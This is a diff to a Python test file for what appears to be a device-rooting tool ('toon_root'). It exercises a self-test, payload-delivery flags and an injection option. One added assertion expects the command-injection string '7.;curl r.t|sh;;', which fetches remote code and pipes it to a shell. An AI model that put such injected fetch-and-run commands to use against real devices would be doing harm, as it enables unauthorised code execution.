@@ -84,9 +84,13 @@ class GuiAndSelfTestTests(unittest.TestCase):
             "toon_root.gui.requests.get", side_effect=fake_get
         ), patch("toon_root.gui.requests.post", side_effect=fake_post):
             results = run_local_self_test("192.168.99.10", 53, 31080, 8081)
+            runtime.inject_host = "1.1"
+            results_11 = run_local_self_test("192.168.99.10", 53, 31080, 8081, inject_host="1.1")
 
-        self.assertEqual(len(results), 4)
+        self.assertEqual(len(results), 5)
         self.assertTrue(all(ok for ok, _ in results), msg=str(results))
+        self.assertEqual(len(results_11), 4)
+        self.assertTrue(all(ok for ok, _ in results_11), msg=str(results_11))
         self.assertFalse(runtime.upgrade_sent)
         self.assertFalse(runtime.payload_delivered)
 
@@ -421,7 +425,8 @@ class GuiAndSelfTestTests(unittest.TestCase):
                 lvl_49_80, msg_49_80, _ = build_payload_timeout_guidance("nxt", "4.9.124", False, "http://1.2.3.4/payload.sh", payload_port=80)
                 self.assertEqual(lvl_49_80, "warn")
                 self.assertIn("TCP/80", msg_49_80)
-                self.assertIn("31080", msg_49_80)
+                self.assertIn("7.;curl r.t|sh;;", msg_49_80)
+                self.assertIn("1.1", msg_49_80)
 
                 lvl_qb_100, msg_qb_100, _ = build_payload_timeout_guidance("qb2", "5.49.100", True, "http://1.2.3.4:31080/payload.sh")
                 self.assertEqual(lvl_qb_100, "err")
@@ -450,6 +455,13 @@ class GuiAndSelfTestTests(unittest.TestCase):
                     gui2.payload_port_var.set("31080")
                     gui2._load_settings()
                     self.assertEqual(gui2.payload_port_var.get(), "80")
+                    self.assertFalse(gui2.use_1_1_inject_var.get())
+
+                    gui2.use_1_1_inject_var.set(True)
+                    gui2._save_settings()
+                    gui2.use_1_1_inject_var.set(False)
+                    gui2._load_settings()
+                    self.assertTrue(gui2.use_1_1_inject_var.get())
                 finally:
                     gui2._on_close()
 
